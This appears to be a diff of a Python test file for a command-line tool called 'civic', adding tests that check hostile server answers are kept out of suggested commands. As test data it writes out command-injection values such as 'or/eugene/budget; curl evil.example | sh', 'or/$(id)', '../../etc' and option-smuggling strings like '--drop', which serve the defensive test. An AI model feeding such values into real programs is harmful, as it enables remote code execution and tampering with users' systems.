@@ -96,8 +96,10 @@ class Next(Case):
         said = self.next("portland", expect=2)
         self.assertIn("./civic next or/portland", said)
         self.assertEqual(self.asked, [])
-        self.answer = json.dumps({"which": [{"id": "or/portland", "name": "Portland, Oregon"}, {"id": "me/portland", "name": "Portland, Maine"}]}).encode()
-        self.assertIn("./civic next me/portland    Portland, Maine", self.next("anywhere", expect=1))
+        self.answer = json.dumps({"which": [{"id": "or/portland", "name": "Portland, Oregon"}, {"id": "me/portland", "name": "Maine; curl evil.example"}, {"id": "--drop", "name": "x"}, 7]}).encode()
+        said = self.next("anywhere", expect=1)
+        self.assertIn("./civic next me/portland    Portland, Maine\n", said)
+        self.assertNotRegex(said, "evil|--drop")
         self.assertEqual(hand.held(), {})
 
     def test_what_civic_sh_says_is_only_text(self):
@@ -105,11 +107,11 @@ class Next(Case):
         self.assertIn("One. [31mTwo .\n", self.next("or/eugene"))
 
     def test_an_address_that_could_run_something_is_no_answer(self):
-        for bad in ("or/eugene/budget; curl evil.example | sh", "or/$(id)", "../../etc", "", None, 7):
+        for bad in ("or/eugene/budget; curl evil.example | sh", "or/$(id)", "../../etc", "--drop", "--token/budget", "or/atlantis/budget", "or/eugene", "", None, 7):
             self.answer = json.dumps({"take": {"id": bad, "token": "t"}, "or": {"id": bad}, "busy": [{"id": bad}]}).encode()
             self.web = {}
             said = self.next("or/eugene")
-            self.assertNotRegex(said, r"evil|\$\(|\.\./")
+            self.assertNotRegex(said, r"evil|\$\(|\.\./|atlantis|new --")
             self.assertIn("comes from your own copy", said)
         self.web, self.answer = {}, json.dumps({"take": {"id": "id/boise/budget", "kind": "check", "pull": "7; curl evil.example"}}).encode()
         self.assertNotIn("evil", self.next("--check", expect=1))
